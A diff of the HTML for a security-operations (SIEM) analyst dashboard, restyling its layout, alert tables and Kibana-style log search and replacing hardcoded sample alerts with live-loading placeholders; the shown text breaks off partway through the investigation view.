@@ -3,244 +3,33 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1">
-    <meta name="theme-color" content="#090909">
+    <meta name="theme-color" content="#000000">
     <meta name="description" content="OBSIDIAN SIEM SOC Analyst dashboard — monitor, investigate, and respond to security alerts.">
     <title>SOC Dashboard | OBSIDIAN SIEM</title>
-    <link rel="stylesheet" href="CSS/styles.css">
-    <style>
-        :root {
-            --soc-accent:  #a3a3a3;
-            --soc-accent2: #f5f5f5;
-            --tp-color:    #ef4444;
-            --fp-color:    #10b981;
-            --escalate-color: #f5f5f5;
-        }
-        .classif-btn {
-            display: inline-flex;
-            align-items: center;
-            gap: 5px;
-            padding: 3px 10px;
-            border-radius: 99px;
-            border: 1px solid transparent;
-            font-size: 11px;
-            font-weight: 600;
-            letter-spacing: .04em;
-            cursor: pointer;
-            transition: background .14s ease, border-color .14s ease, color .14s ease, transform .1s ease;
-            background: transparent;
-        }
-        .classif-btn:hover { transform: scale(1.05); }
-        .classif-btn.tp-btn  { border-color: rgba(239, 68, 68, 0.25); color: var(--tp-color); background: rgba(239,68,68,.12); }
-        .classif-btn.fp-btn  { border-color: rgba(16, 185, 129, 0.25); color: var(--fp-color); background: rgba(16,185,129,.12); }
-        .classif-btn.tp-btn.active  { background: var(--tp-color); color: #fff; border-color: var(--tp-color); }
-        .classif-btn.fp-btn.active  { background: var(--fp-color); color: #fff; border-color: var(--fp-color); }
-        .action-btn {
-            display: inline-flex;
-            align-items: center;
-            gap: 6px;
-            padding: 5px 12px;
-            border-radius: 6px;
-            border: none;
-            font-size: 12px;
-            font-weight: 600;
-            cursor: pointer;
-            transition: all .14s ease;
-        }
-        .action-btn:hover { transform: translateY(-1px); }
-        .action-btn.escalate { background: #f5f5f5; color: #090909; font-weight: 650; }
-        .action-btn.escalate:hover { background: #ffffff; box-shadow: 0 0 12px rgba(255,255,255,.15); }
-        .action-btn.contain  { background: rgba(255,255,255,.06); color: #f5f5f5; border: 1px solid rgba(255,255,255,.14); }
-        .action-btn.contain:hover { background: rgba(255,255,255,.1); }
-        .action-btn.active-contain {
-            background: rgba(239, 68, 68, 0.16) !important;
-            color: #ef4444 !important;
-            border: 1px solid rgba(239, 68, 68, 0.45) !important;
-            box-shadow: 0 0 10px rgba(239, 68, 68, 0.2);
-        }
-        .action-btn.active-contain:hover {
-            background: rgba(239, 68, 68, 0.25) !important;
-        }
-        .action-btn.active-escalate {
-            background: rgba(245, 158, 11, 0.16) !important;
-            color: #f59e0b !important;
-            border: 1px solid rgba(245, 158, 11, 0.45) !important;
-            box-shadow: 0 0 10px rgba(245, 158, 11, 0.2);
-        }
-        .action-btn.active-escalate:hover {
-            background: rgba(245, 158, 11, 0.25) !important;
-        }
-        .detail-drawer {
-            display: none;
-            background: rgba(18, 18, 18, 0.88);
-            backdrop-filter: blur(20px) saturate(180%);
-            -webkit-backdrop-filter: blur(20px) saturate(180%);
-            border: 1px solid rgba(255,255,255,.08);
-            border-top: 2px solid rgba(255,255,255,.14);
-            padding: 18px 22px;
-            border-radius: 0 0 8px 8px;
-            animation: slideDown .2s cubic-bezier(0.16, 1, 0.3, 1);
-        }
-        .detail-drawer.open { display: block; }
-        @keyframes slideDown {
-            from { opacity: 0; transform: translateY(-8px); }
-            to   { opacity: 1; transform: translateY(0); }
-        }
-        .detail-grid {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
-            gap: 14px;
-            margin-bottom: 14px;
-        }
-        .detail-item dt {
-            font-size: 10px;
-            text-transform: uppercase;
-            letter-spacing: 1px;
-            color: #737373;
-            margin-bottom: 4px;
-        }
-        .detail-item dd {
-            font-size: 12px;
-            font-weight: 500;
-            color: #f5f5f5;
-            font-family: 'JetBrains Mono', 'SF Mono', Monaco, Consolas, monospace;
-        }
-        .evidence-log {
-            background: #090909;
-            border: 1px solid rgba(255,255,255,.05);
-            border-radius: 6px;
-            padding: 12px 14px;
-            font-size: 11px;
-            font-family: 'JetBrains Mono', 'SF Mono', Monaco, Consolas, monospace;
-            color: #a3a3a3;
-            max-height: 140px;
-            overflow-y: auto;
-            line-height: 1.7;
-        }
-        .evidence-log .log-critical { color: #ef4444; }
-        .evidence-log .log-warn     { color: #f59e0b; }
-        .evidence-log .log-ok       { color: #10b981; }
-        .report-form textarea {
-            width: 100%;
-            box-sizing: border-box;
-            background: #181818;
-            border: 1px solid rgba(255,255,255,.08);
-            border-radius: 6px;
-            color: #f5f5f5;
-            padding: 10px 12px;
-            font-size: 12px;
-            font-family: inherit;
-            resize: vertical;
-            min-height: 80px;
-            transition: border-color .12s ease, box-shadow .12s ease;
-        }
-        .report-form textarea:focus { outline: none; border-color: rgba(255,255,255,.14); box-shadow: 0 0 0 2px rgba(255,255,255,.1); }
-        .report-form select {
-            background: #181818;
-            border: 1px solid rgba(255,255,255,.08);
-            border-radius: 6px;
-            color: #f5f5f5;
-            padding: 8px 12px;
-            font-size: 12px;
-            cursor: pointer;
-        }
-        .report-entry {
-            border-left: 3px solid #a3a3a3;
-            padding: 10px 14px;
-            margin-bottom: 10px;
-            background: #181818;
-            border-radius: 0 6px 6px 0;
-            font-size: 12px;
-        }
-        .report-entry .report-meta {
-            font-size: 10px;
-            color: #737373;
-            margin-top: 4px;
-        }
-        .respond-card {
-            background: #181818;
-            border-radius: 8px;
-            padding: 16px 18px;
-            margin-bottom: 12px;
-            display: flex;
-            align-items: flex-start;
-            gap: 14px;
-            border: 1px solid rgba(255,255,255,.08);
-            transition: border-color .12s ease;
-        }
-        .respond-card:hover { border-color: rgba(255,255,255,.14); }
-        .respond-card-icon {
-            width: 36px; height: 36px;
-            border-radius: 8px;
-            display: flex; align-items: center; justify-content: center;
-            font-size: 18px;
-            flex-shrink: 0;
-        }
-        .icon-red   { background: rgba(239,68,68,.12); }
-        .icon-amber { background: rgba(245,158,11,.12); }
-        .icon-teal  { background: rgba(16,185,129,.12); }
-        .respond-body { flex: 1; }
-        .respond-body h4 { margin: 0 0 5px; font-size: 13px; color: #f5f5f5; }
-        .respond-body p  { margin: 0 0 10px; font-size: 12px; color: #737373; line-height: 1.5; }
-        .respond-actions { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 10px; }
-        .checklist-item {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            padding: 6px 0;
-            font-size: 12px;
-            cursor: pointer;
-            color: #a3a3a3;
-            transition: color .12s ease;
-        }
-        .checklist-item input[type=checkbox] { accent-color: #10b981; cursor: pointer; }
-        .pattern-tag {
-            display: inline-block;
-            padding: 2px 8px;
-            background: rgba(255,255,255,.06);
-            color: #f5f5f5;
-            border: 1px solid rgba(255,255,255,.08);
-            border-radius: 4px;
-            font-size: 10px;
-            font-weight: 600;
-            margin: 2px;
-        }
-        .drawer-toggle-row {
-            display: flex;
-            align-items: center;
-            gap: 14px;
-            flex: 1;
-            cursor: pointer;
-        }
-        .inv-header {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            padding: 14px 18px;
-            cursor: pointer;
-            border-bottom: 1px solid rgba(255,255,255,.08);
-            transition: background .12s ease;
-        }
-        .inv-header:hover { background: rgba(255,255,255,.03); }
-        .inv-card { margin-bottom: 14px; border-radius: 8px; overflow: hidden; border: 1px solid rgba(255,255,255,.08); }
-        @media (max-width: 900px) {
-            .report-grid { grid-template-columns: 1fr !important; }
-        }
-    </style>
+    <link rel="stylesheet" href="CSS/style.css?v=20261217b">
 </head>
 <body data-access="soc">
 <div class="app-shell">
     <aside class="sidebar" id="sidebar">
-        <a class="brand" href="#soc-dashboard" data-view-link="soc-dashboard" aria-label="OBSIDIAN SIEM SOC dashboard">
-            <span class="brand-mark" aria-hidden="true"><svg viewBox="0 0 24 24" focusable="false"><path d="M2.5 12s3.2-6 9.5-6 9.5 6 9.5 6-3.2 6-9.5 6-9.5-6-9.5-6Z"/><circle cx="12" cy="12" r="3.2"/><circle class="brand-eye-pupil" cx="12" cy="12" r="1.15"/><path class="brand-eye-scan" d="M15.2 15.2 18 18"/></svg></span>
-            <span class="brand-name">OBSIDIAN <span>SIEM</span><small>SOC ANALYST</small></span>
-        </a>
+        <div class="sidebar-brand-row">
+            <a class="brand in-brand-row" href="#soc-dashboard" data-view-link="soc-dashboard" aria-label="OBSIDIAN SIEM SOC dashboard">
+                <span class="brand-mark" aria-hidden="true">
+                    <svg viewBox="0 0 32 32" focusable="false">
+                        <path d="M16 2.5 5 6.8v7.6c0 6.8 4.6 12.6 11 14.6 6.4-2 11-7.8 11-14.6V6.8L16 2.5Z"/>
+                        <text x="16" y="19.5" text-anchor="middle" font-family="'Plus Jakarta Sans', sans-serif" font-size="8.2" font-weight="800" letter-spacing="-0.2" fill="currentColor" stroke="none">OBS</text>
+                    </svg>
+                </span>
+                <span class="brand-name">OBSIDIAN <span>SIEM</span><small>SOC ANALYST</small></span>
+            </a>
+            <button class="sidebar-collapse-inner" type="button" data-sidebar-toggle aria-label="Hide navigation" aria-controls="sidebar" aria-expanded="true" title="Hide sidebar">«</button>
+        </div>
         <p class="nav-heading">WORKSPACE</p>
         <nav class="primary-nav" aria-label="Primary navigation">
             <a class="nav-link active" href="#soc-dashboard" data-view-link="soc-dashboard">
                 <span class="nav-icon" aria-hidden="true">◫</span><span>Dashboard</span>
             </a>
             <a class="nav-link" href="#soc-alerts" data-view-link="soc-alerts">
-                <span class="nav-icon" aria-hidden="true">⚠</span><span>Security Alerts</span><span class="nav-count nav-count-hot" id="nav-open-count">3</span>
+                <span class="nav-icon" aria-hidden="true">!</span><span>Security Alerts</span><span class="nav-count nav-count-hot" id="nav-open-count">3</span>
             </a>
             <a class="nav-link" href="#soc-investigate" data-view-link="soc-investigate">
                 <span class="nav-icon" aria-hidden="true">◷</span><span>Investigate</span>
@@ -255,14 +44,17 @@
         <div class="sidebar-bottom">
             <div class="sidebar-status">
                 <span class="status-orbit" aria-hidden="true"><span></span></span>
-                <div><strong>Live MySQL Environment</strong><small>UTC: <time data-live-clock>2026-10-20 00:00:00</time></small></div>
-                <span class="live-dot" aria-label="Live"></span>
+                <div><strong>Live SIEM Engine</strong><small>UTC: <time data-live-clock>2026-10-20 00:00:00</time></small></div>
+                <span class="live-dot" aria-label="ACTIVATED"></span>
             </div>
-            <a class="profile-card logout-link" href="login.html">
-                <span class="avatar" data-account-initial>S</span>
-                <span class="profile-copy"><strong data-account-name>Analyst</strong><small>SOC Analyst · Sign out</small></span>
-                <span class="profile-menu" aria-hidden="true">↪</span>
-            </a>
+            <div class="sidebar-account-footer">
+                <a class="profile-card" href="profile.html" title="View profile &amp; change password">
+                    <span class="avatar" data-account-initial>S</span>
+                    <span class="profile-copy"><strong data-account-name>Analyst</strong><small data-account-role>SOC Analyst</small></span>
+                    <span class="profile-menu" aria-hidden="true">→</span>
+                </a>
+                <a class="logout-link" href="login.html"><span class="nav-icon">↪</span>Sign out</a>
+            </div>
         </div>
     </aside>
 
@@ -271,13 +63,14 @@
     <main class="main-area">
         <header class="topbar">
             <div class="topbar-leading">
-                <button class="mobile-menu" id="mobile-menu" type="button" aria-label="Open navigation" aria-controls="sidebar" aria-expanded="false">☰</button>
+                <button class="sidebar-toggle" id="mobile-menu" type="button" data-sidebar-toggle aria-label="Hide navigation" aria-controls="sidebar" aria-expanded="true" title="Hide sidebar">
+                    <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="4" width="18" height="16" rx="2"/><line x1="9" y1="4" x2="9" y2="20"/></svg>
+                </button>
                 <div class="breadcrumbs"><span>SOC Workspace</span><span class="crumb-separator">/</span><strong id="view-breadcrumb">Dashboard</strong></div>
             </div>
             <div class="topbar-actions">
-                <span class="secure-pill"><span class="live-dot"></span><span>SOC Mode · Live monitoring</span></span>
+                <span class="secure-pill"><span class="live-dot"></span><span>SOC Monitoring · ACTIVATED</span></span>
                 <button class="icon-button notification-button" id="alerts-shortcut-soc" type="button" aria-label="Open security alerts">!<span class="notification-dot"></span></button>
-                <div class="topbar-avatar" data-account-initial aria-label="Signed-in analyst">S</div>
             </div>
         </header>
 
@@ -286,39 +79,33 @@
             <!-- ═══════════════════════════════ DASHBOARD ═════════════════════════════════ -->
             <section class="view-panel active" id="view-soc-dashboard" data-view="soc-dashboard">
                 <div class="page-heading">
-                    <div>
-                        <div class="eyebrow"><span class="eyebrow-mark"></span> <time data-live-clock>2026-10-20 00:00:00</time> UTC <span class="eyebrow-divider">/</span> SOC LIVE OVERVIEW</div>
-                        <h1>Security <span>at a glance.</span></h1>
-                        <p class="page-description">Your real-time view of ongoing security events and alerts requiring attention.</p>
-                    </div>
+                    <h1>Overview</h1>
                     <div style="display:flex;align-items:center;gap:8px;">
                         <input type="file" id="kibana-import-file-input" accept=".log,.txt,.json,.ndjson,.csv" style="display:none;" aria-label="Import logs file">
-                        <button class="button button-quiet" id="kibana-import-logs-btn" type="button" title="Select log file (.log, .txt, .json, .ndjson, .csv)">
-                            <span aria-hidden="true">📥</span> Import Logs
-                        </button>
-                        <button class="button button-quiet" id="soc-refresh" type="button"><span aria-hidden="true">↻</span> Refresh</button>
+                        <button class="button button-quiet" id="kibana-import-logs-btn" type="button" title="Select log file (.log, .txt, .json, .ndjson, .csv)">Import Logs</button>
+                        <button class="button button-quiet" id="soc-refresh" type="button">↻ Refresh</button>
                     </div>
                 </div>
 
                 <section class="kpi-grid" aria-label="SOC summary">
                     <article class="kpi-card kpi-threats">
-                        <div class="kpi-top"><span class="kpi-label">Open alerts</span><span class="kpi-icon icon-orange">⚠</span></div>
-                        <div class="kpi-value-row"><strong class="kpi-value" id="dash-open">3</strong><span class="delta delta-up">↑ needs attention</span></div>
-                        <div class="sparkline sparkline-orange" aria-hidden="true"><svg viewBox="0 0 180 38"><path class="spark-fill" d="M0 30 L18 25 L35 28 L54 14 L72 21 L90 17 L109 23 L127 8 L145 15 L163 5 L180 10 L180 38 L0 38 Z"></path><path class="spark-line" d="M0 30 L18 25 L35 28 L54 14 L72 21 L90 17 L109 23 L127 8 L145 15 L163 5 L180 10"></path></svg><span>LIVE</span></div>
+                        <div class="kpi-top"><span class="kpi-label">Open alerts</span></div>
+                        <div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="dash-open">0</strong><span class="delta delta-up">active queue</span></div>
+                        <div class="sparkline" aria-hidden="true"><svg viewBox="0 0 180 38"><path class="spark-fill" d="M0 30 L18 25 L35 28 L54 14 L72 21 L90 17 L109 23 L127 8 L145 15 L163 5 L180 10 L180 38 L0 38 Z"></path><path class="spark-line" d="M0 30 L18 25 L35 28 L54 14 L72 21 L90 17 L109 23 L127 8 L145 15 L163 5 L180 10"></path></svg><span>LIVE</span></div>
                     </article>
                     <article class="kpi-card">
-                        <div class="kpi-top"><span class="kpi-label">True Positives</span><span class="kpi-icon icon-orange">⌁</span></div>
-                        <div class="kpi-value-row"><strong class="kpi-value" id="dash-tp">2</strong><span class="delta">confirmed threats</span></div>
-                        <div class="kpi-foot"><span class="progress-track"><span class="progress-orange" style="width:67%"></span></span><span>67% of classified</span></div>
+                        <div class="kpi-top"><span class="kpi-label">True Positives</span></div>
+                        <div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="dash-tp">0</strong><span class="delta">confirmed threats</span></div>
+                        <div class="kpi-foot"><span class="progress-track"><span id="dash-tp-bar" style="width:0%"></span></span><span id="dash-tp-pct">0% of classified</span></div>
                     </article>
                     <article class="kpi-card">
-                        <div class="kpi-top"><span class="kpi-label">False Positives</span><span class="kpi-icon icon-green">✓</span></div>
-                        <div class="kpi-value-row"><strong class="kpi-value" id="dash-fp">1</strong><span class="delta delta-good">cleared today</span></div>
-                        <div class="kpi-foot"><span class="progress-track"><span class="progress-green" style="width:33%"></span></span><span>33% of classified</span></div>
+                        <div class="kpi-top"><span class="kpi-label">False Positives</span></div>
+                        <div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="dash-fp">0</strong><span class="delta">cleared today</span></div>
+                        <div class="kpi-foot"><span class="progress-track"><span id="dash-fp-bar" style="width:0%"></span></span><span id="dash-fp-pct">0% of classified</span></div>
                     </article>
                     <article class="kpi-card">
-                        <div class="kpi-top"><span class="kpi-label">Resolved today</span><span class="kpi-icon icon-blue">✓</span></div>
-                        <div class="kpi-value-row"><strong class="kpi-value">8</strong><span class="health-indicator"><span class="live-dot"></span>On track</span></div>
+                        <div class="kpi-top"><span class="kpi-label">Resolved today</span><span class="badge badge-state-active">ACTIVATED</span></div>
+                        <div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="dash-resolved">0</strong></div>
                         <div class="kpi-foot health-foot"><span>Since 12:00 AM UTC</span></div>
                     </article>
                 </section>
@@ -337,8 +124,9 @@
                         <div class="kibana-time-presets" style="display:flex;gap:4px;margin-left:4px;">
                             <button type="button" class="kibana-btn kibana-btn-preset" data-preset="15m">15m</button>
                             <button type="button" class="kibana-btn kibana-btn-preset" data-preset="1h">1h</button>
-                            <button type="button" class="kibana-btn kibana-btn-preset active" data-preset="24h">24h</button>
+                            <button type="button" class="kibana-btn kibana-btn-preset" data-preset="24h">24h</button>
                             <button type="button" class="kibana-btn kibana-btn-preset" data-preset="7d">7d</button>
+                            <button type="button" class="kibana-btn kibana-btn-preset active" data-preset="30d">All (30d)</button>
                         </div>
                     </div>
                     <button type="button" class="kibana-btn kibana-btn-primary" id="kibana-apply-time-filter">
@@ -371,7 +159,7 @@
                         </div>
                         <div class="chart-brush-selection" id="chart-brush-selection" hidden></div>
                         <div class="chart-brush-bar" id="chart-brush-bar" hidden>
-                            <span>Selected: <strong id="chart-brush-text" style="color:var(--color-info);">--</strong></span>
+                            <span>Selected: <strong id="chart-brush-text" style="color:#FFFFFF;">--</strong></span>
                             <button type="button" class="kibana-btn kibana-btn-primary" id="chart-brush-apply-btn" style="padding:3px 10px;font-size:11px;">Apply Selection</button>
                             <button type="button" class="kibana-btn kibana-btn-preset" id="chart-brush-cancel-btn" style="padding:3px 8px;font-size:11px;" title="Cancel selection">✕</button>
                         </div>
@@ -382,37 +170,42 @@
 
                 <!-- ════════════════ LOWER SECTION: RECENT SECURITY LOGS (KIBANA DISCOVER) ════════════════ -->
                 <section class="panel kibana-discover-panel" style="margin-bottom:24px;" aria-labelledby="discover-heading">
-                    <div class="panel-heading" style="border-bottom:1px solid rgba(255,255,255,0.08);padding:14px 18px;">
+                    <div class="panel-heading" style="border-bottom:1px solid var(--border);padding:14px 18px;">
                         <div>
                             <div class="panel-title-row">
-                                <span class="section-mark section-mark-orange"></span>
+                                <span class="section-mark"></span>
                                 <h2 id="discover-heading">Recent Security Logs</h2>
                                 <span class="kibana-hits-badge" id="kibana-hits-badge">Showing <strong>0</strong> hits</span>
                             </div>
-                            <p>Explore raw security telemetry inspired by Elastic/Kibana Discover &middot; Drag fields to customize columns.</p>
+                            <p>Explore raw security telemetry &middot; Drag fields to customize columns.</p>
                         </div>
-                        <span class="timerange-pill" id="active-timerange-display" style="font-size:11px;padding:4px 12px;border-radius:20px;background:var(--color-info-bg);color:var(--color-info);border:1px solid rgba(148,163,184,.25);font-family:'JetBrains Mono',monospace;">Last 24 Hours</span>
+                        <span class="badge badge-neutral" id="active-timerange-display">Last 24 Hours</span>
                     </div>
 
                     <!-- Kibana Search Bar -->
                     <div class="kibana-search-bar">
                         <div class="kibana-search-input-wrap">
                             <span class="kibana-search-icon" aria-hidden="true">🔍</span>
-                            <input type="search" id="kibana-search-input" class="kibana-search-input" placeholder="KQL / Search logs (e.g. user.name: admin or process_name: powershell.exe)..." aria-label="Search security logs">
+                            <input type="search" id="kibana-search-input" class="kibana-search-input" placeholder="KQL or plain English (e.g. failed ssh logins from 192.168.1.105)..." aria-label="Search security logs">
                         </div>
+                        <button type="button" class="button-ai-filter" id="kibana-ai-query-btn" title="Translate plain English into SIEM filter with Gemini AI">AI Filter</button>
                         <select id="kibana-level-filter" class="kibana-select" aria-label="Filter by log severity">
                             <option value="">All log.level</option>
-                            <option value="INFO">INFO</option>
-                            <option value="WARN">WARN</option>
+                            <option value="CRITICAL">CRITICAL</option>
                             <option value="ERROR">ERROR</option>
+                            <option value="WARN">WARN</option>
+                            <option value="INFO">INFO</option>
                             <option value="DEBUG">DEBUG</option>
                         </select>
                         <select id="kibana-dataset-filter" class="kibana-select" aria-label="Filter by event dataset">
                             <option value="">All event.dataset</option>
+                            <option value="system.auth">system.auth</option>
+                            <option value="nginx.access">nginx.access</option>
+                            <option value="windows.powershell">windows.powershell</option>
+                            <option value="network.firewall">network.firewall</option>
+                            <option value="system.sudo">system.sudo</option>
                             <option value="endpoint.process">endpoint.process</option>
                             <option value="auth.audit">auth.audit</option>
-                            <option value="network.traffic">network.traffic</option>
-                            <option value="host.system">host.system</option>
                         </select>
                         <button type="button" class="kibana-btn kibana-btn-preset" id="kibana-reset-columns-btn" title="Reset table to default columns">Reset Columns</button>
                     </div>
@@ -441,8 +234,8 @@
                         <!-- Right Column: Table Area -->
                         <div class="kibana-table-area" id="kibana-table-area">
                             <div class="kibana-table-meta-bar">
-                                <span>Columns: <strong id="kibana-col-count" style="color:#f5f5f5;">6</strong> visible &middot; Click header to sort &middot; Drag header to reorder</span>
-                                <span>Drag fields here or click <b style="color:var(--color-info);">+</b></span>
+                                <span>Columns: <strong id="kibana-col-count" style="color:#FFFFFF;">6</strong> visible &middot; Click header to sort &middot; Drag header to reorder</span>
+                                <span>Drag fields here or click <b style="color:#FFFFFF;">+</b></span>
                             </div>
                             <div class="kibana-drop-banner" id="kibana-drop-banner" aria-hidden="true">
                                 ✦ Drop field here to add as a new column
@@ -484,249 +277,104 @@
                     </div>
                 </section>
 
-                <footer class="page-footer"><span><span class="live-dot"></span> Data refreshes automatically</span><span>OBSIDIAN SIEM SOC Console <span class="footer-separator">·</span> Live MySQL Environment</span></footer>
+                <footer class="page-footer"><span><span class="live-dot"></span> Data refreshes automatically</span><span>OBSIDIAN SIEM SOC Console <span class="footer-separator">·</span> Live Telemetry Environment</span></footer>
             </section>
 
             <!-- ═══════════════════════════════ SECURITY ALERTS ════════════════════════════ -->
             <section class="view-panel secondary-view" id="view-soc-alerts" data-view="soc-alerts" hidden>
                 <div class="page-heading">
-                    <div><div class="eyebrow"><span class="eyebrow-mark"></span> DETECTION &amp; RESPONSE</div><h1>Security alerts</h1><p class="page-description">Monitor and triage all incoming security alerts. Classify each as a True Positive (🔴) or False Positive (🟢).</p></div>
+                    <h1>Security Alerts</h1>
                 </div>
                 <section class="kpi-grid" aria-label="Alert summary">
-                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">Open alerts</span><span class="kpi-icon icon-orange">!</span></div><div class="kpi-value-row"><strong class="kpi-value" id="al-open">3</strong></div><div class="kpi-foot">Across all detection rules</div></article>
-                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">True Positives</span><span class="kpi-icon icon-orange">⌁</span></div><div class="kpi-value-row"><strong class="kpi-value" id="al-tp">2</strong></div><div class="kpi-foot">Confirmed real threats</div></article>
-                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">False Positives</span><span class="kpi-icon icon-green">✓</span></div><div class="kpi-value-row"><strong class="kpi-value" id="al-fp">1</strong></div><div class="kpi-foot">Benign, cleared today</div></article>
-                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">Resolved today</span><span class="kpi-icon icon-blue">◷</span></div><div class="kpi-value-row"><strong class="kpi-value">8</strong></div><div class="kpi-foot">Since 12:00 AM</div></article>
+                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">Open alerts</span></div><div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="al-open">0</strong></div><div class="kpi-foot">Across all detection rules</div></article>
+                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">True Positives</span></div><div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="al-tp">0</strong></div><div class="kpi-foot">Confirmed real threats</div></article>
+                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">False Positives</span></div><div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="al-fp">0</strong></div><div class="kpi-foot">Benign, cleared today</div></article>
+                    <article class="kpi-card"><div class="kpi-top"><span class="kpi-label">Resolved today</span></div><div class="kpi-value-row"><strong class="kpi-value tabular-nums" id="al-resolved">0</strong></div><div class="kpi-foot">Since 12:00 AM UTC</div></article>
                 </section>
                 <section class="panel table-panel">
                     <div class="panel-heading">
-                        <div><div class="panel-title-row"><span class="section-mark section-mark-orange"></span><h2>Active security incidents</h2></div><p>Classify alerts, then mark resolved when addressed.</p></div>
+                        <div><div class="panel-title-row"><span class="section-mark"></span><h2>Active security incidents</h2></div><p>Classify alerts, inspect evidence, or run Gemini AI triage.</p></div>
                         <div class="table-tools">
-                            <label class="table-filter">Severity<select aria-label="Filter by severity" data-table-filter="#full-alerts-table" data-filter-column="4"><option value="">All severities</option><option value="High">High</option><option value="Medium">Medium</option><option value="Low">Low</option></select></label>
-                            <label class="table-filter">Status<select aria-label="Filter by status" data-table-filter="#full-alerts-table" data-filter-column="5"><option value="">All statuses</option><option value="New">New</option><option value="Investigating">Investigating</option><option value="Resolved">Resolved</option></select></label>
+                            <label class="table-filter">Severity<select aria-label="Filter by severity" data-table-filter="#full-alerts-table" data-filter-column="4"><option value="">All severities</option><option value="CRITICAL">Critical</option><option value="HIGH">High</option><option value="MEDIUM">Medium</option><option value="LOW">Low</option></select></label>
+                            <label class="table-filter">Status<select aria-label="Filter by status" data-table-filter="#full-alerts-table" data-filter-column="5"><option value="">All statuses</option><option value="OPEN">Open</option><option value="INVESTIGATING">Investigating</option><option value="CONFIRMED">Confirmed</option><option value="RESOLVED">Resolved</option><option value="FALSE_POSITIVE">False Positive</option></select></label>
                             <label class="search-box"><span aria-hidden="true">⌕</span><input type="search" placeholder="Search alerts" aria-label="Search alerts" data-search-input="#full-alerts-table" data-empty-state="#full-alert-empty"></label>
                         </div>
                     </div>
                     <div class="table-wrap">
                         <table id="full-alerts-table">
-                            <thead><tr><th>Alert ID</th><th>Detection rule</th><th>Source IP</th><th>Source MAC</th><th>Severity</th><th>Status</th><th>First seen</th><th>Classification</th><th>Action</th></tr></thead>
+                            <thead><tr><th>Alert ID</th><th>Detection rule</th><th>Source IP</th><th>Target Host</th><th>Severity</th><th>Status</th><th>Last seen</th><th>Classification</th><th>Action</th></tr></thead>
                             <tbody>
-                                <tr data-searchable>
-                                    <td class="table-primary">ALT-501</td><td>Brute force &middot; 5+ failed logins</td>
-                                    <td class="mono">192.168.1.105</td><td class="mono">00:1A:2B:3C:4D:5E</td>
-                                    <td><span class="badge badge-danger">High</span></td>
-                                    <td><span class="badge badge-warning" data-alert-status>Investigating</span></td>
-                                    <td>14:22:10</td>
-                                    <td style="white-space:nowrap;">
-                                        <button class="classif-btn tp-btn active" data-classif="tp" data-alert="full-501" title="True Positive">🔴 TP</button>
-                                        <button class="classif-btn fp-btn" data-classif="fp" data-alert="full-501" title="False Positive">🟢 FP</button>
-                                    </td>
-                                    <td><button type="button" class="table-action" data-resolve="ALT-501">Mark resolved</button></td>
-                                </tr>
-                                <tr data-searchable>
-                                    <td class="table-primary">ALT-502</td><td>Multiple failed logins</td>
-                                    <td class="mono">45.33.21.90</td><td class="mono">00:25:96:FF:FE:12</td>
-                                    <td><span class="badge badge-warning">Medium</span></td>
-                                    <td><span class="badge" data-alert-status>New</span></td>
-                                    <td>13:05:44</td>
-                                    <td style="white-space:nowrap;">
-                                        <button class="classif-btn tp-btn" data-classif="tp" data-alert="full-502" title="True Positive">🔴 TP</button>
-                                        <button class="classif-btn fp-btn" data-classif="fp" data-alert="full-502" title="False Positive">🟢 FP</button>
-                                    </td>
-                                    <td><button type="button" class="table-action" data-resolve="ALT-502">Mark resolved</button></td>
-                                </tr>
-                                <tr data-searchable>
-                                    <td class="table-primary">ALT-503</td><td>Unusual sign-in location</td>
-                                    <td class="mono">103.28.54.10</td><td class="mono">3C:52:82:AB:CD:EF</td>
-                                    <td><span class="badge badge-blue">Low</span></td>
-                                    <td><span class="badge" data-alert-status>New</span></td>
-                                    <td>12:48:03</td>
-                                    <td style="white-space:nowrap;">
-                                        <button class="classif-btn tp-btn" data-classif="tp" data-alert="full-503" title="True Positive">🔴 TP</button>
-                                        <button class="classif-btn fp-btn active" data-classif="fp" data-alert="full-503" title="False Positive">🟢 FP</button>
-                                    </td>
-                                    <td><button type="button" class="table-action" data-resolve="ALT-503">Mark resolved</button></td>
-                                </tr>
+                                <tr><td colspan="9" style="text-align:center;color:var(--text-muted);padding:1.5rem;">Loading live security incidents...</td></tr>
                             </tbody>
                         </table>
-                        <div id="full-alert-empty" class="empty-row">No alerts match your search.</div>
+                        <div id="full-alert-empty" class="empty-row" hidden>No alerts match your search.</div>
                     </div>
                 </section>
-                <div class="table-muted">Live MySQL Data · Alert actions update this page only.</div>
+                <div class="table-muted">Live SIEM Data · Click any alert row to open the slide-over inspector or pivot on source IP.</div>
             </section>
 
             <!-- ═══════════════════════════════ INVESTIGATE ═══════════════════════════════ -->
             <section class="view-panel secondary-view" id="view-soc-investigate" data-view="soc-investigate" hidden>
                 <div class="page-heading">
-                    <div><div class="eyebrow"><span class="eyebrow-mark"></span> INVESTIGATE · ANALYSE · CLASSIFY</div><h1>Investigate alerts</h1><p class="page-description">Check logs and gather evidence to determine whether an alert is a real threat or a false alarm.</p></div>
-                </div>
-
-                <!-- ALT-501 -->
-                <div class="inv-card panel">
-                    <div class="inv-header panel-heading" data-toggle-drawer="drawer-501">
-                        <div class="drawer-toggle-row">
-                            <span class="severity-badge severity-high" style="flex-shrink:0;"><i></i>High</span>
-                            <div>
-                                <div style="font-weight:700;font-size:.95rem;">ALT-501 &mdash; Brute force &middot; 5+ failed logins</div>
